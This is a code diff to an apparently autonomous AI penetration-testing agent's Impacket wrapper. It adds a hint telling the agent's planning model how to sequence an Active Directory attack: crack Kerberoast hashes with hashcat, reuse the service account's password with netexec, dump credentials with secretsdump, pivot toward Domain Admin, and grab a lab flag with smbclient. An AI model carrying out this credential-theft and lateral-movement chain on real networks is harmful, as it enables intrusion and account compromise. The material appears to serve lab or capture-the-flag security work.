@@ -414,6 +414,21 @@ func (w ImpacketWrapper) Execute(ctx context.Context, inv Invocation) (*Output, 
 				if u := extractHashUser(m[0]); u != "" {
 					detail["username"] = u
 				}
+				// Kill-chain SEQUENCING hint. The model reliably
+				// REACHES for end-game moves (secretsdump / DCSync)
+				// straight off a low-priv foothold, skipping the
+				// crack+escalate middle. DCSync needs Domain Admin /
+				// replication rights the foothold does NOT have, so
+				// it fails and the run stalls. Spell out the order so
+				// the Strategist sees it in PriorFindings:
+				detail["next_steps"] = "NEXT, IN ORDER (do NOT jump to secretsdump/DCSync — you are not Domain Admin yet): " +
+					"(1) CRACK this hash offline: `shell_exec hashcat -m 13100 <hash-file> /usr/share/wordlists/rockyou.txt` " +
+					"(asreproast uses -m 18200). " +
+					"(2) The cracked password belongs to the SERVICE ACCOUNT. An MSSQLSvc SPN means that account is typically LOCAL ADMIN on the SQL host named in the SPN (e.g. MSSQLSvc/castelblack...). " +
+					"(3) Authenticate to THAT host with the cracked cred (`netexec smb <spn-host> -u <svc> -p <cracked>`); a `(Pwn3d!)` there means local admin. " +
+					"(4) Run `secretsdump` against the host you now own to harvest more creds / the local SAM, then pivot toward Domain Admin. " +
+					"(5) ONLY run secretsdump/DCSync against the DC once you hold Domain Admin or replication rights. " +
+					"(6) Once you have admin on the DC, read the flag: `smbclient //<dc>/C$ -U '<user>%<pass>' -c 'get flag.txt -'`."
 			case "ntlm_hash_dumped":
 				// Pattern captures m[1]=username; full line
 				// m[0] is `Domain\user:RID:LM:NT:::`. Split for
